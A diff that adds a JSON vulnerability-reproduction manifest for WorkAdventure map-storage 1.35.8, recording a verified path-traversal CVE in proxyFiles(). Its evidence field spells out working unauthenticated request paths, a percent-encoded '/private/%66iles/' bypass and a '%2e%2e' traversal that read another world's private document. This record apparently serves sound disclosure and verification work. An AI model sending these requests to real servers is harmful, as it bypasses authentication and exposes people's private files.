@@ -1,0 +1,28 @@
+{
+  "schema": 1,
+  "software": "workadventure-map-storage",
+  "version": "1.35.8",
+  "image": {
+    "tag": "workadventure-map-storage:1.35.8",
+    "digest": "sha256:ee8863bb24d9b046b2f0144f082a8d87507a6202a7d2c2fad51458bc8598416b",
+    "role": "repro",
+    "tar_sha256": "31953c53bc6e9d3e9b5b1e21ea76b04add552e0b65fcda740c1e02d96280d284",
+    "tar_bytes": 389395456
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-157911",
+      "verdict": "PASS",
+      "evidence": "unauthenticated GET /private/%66iles/<own private> -> 200 with world-a private doc and GET /x/%2e%2e/%2e%2e/victim-world.example/private/files/passport-7c9d2e1a-5b3f-4a6e-8c0d-1f2e3a4b5c6d.txt -> 200 with victim-world private doc (control: GET /private/files/<same file> without token -> 403)",
+      "verified_on": "sha256:ee8863bb24d9b046b2f0144f082a8d87507a6202a7d2c2fad51458bc8598416b",
+      "verified_at": "2026-12-24T02:54:45Z",
+      "nonce": "RV-05bf11579e5bf384e4174af1",
+      "poc": "poc/cve-2026-157911.py",
+      "pcap": "evidence/CVE-2026-157911.pcap",
+      "pcap_sha256": "cab929d5b8692f5aec1b1a72dd70af18a5c9aecd347c5a1a35139fb8521a4c07",
+      "pcap_packets": 70,
+      "title": "WorkAdventure map-storage < 1.36.0 proxyFiles() 路径穿越（CWE-22）：未认证请求用百分号编码路径绕过 /private/files JWT 门并读取任意 world 的私有文档",
+      "report": "REPORT-CVE-2026-157911.md"
+    }
+  ]
+}
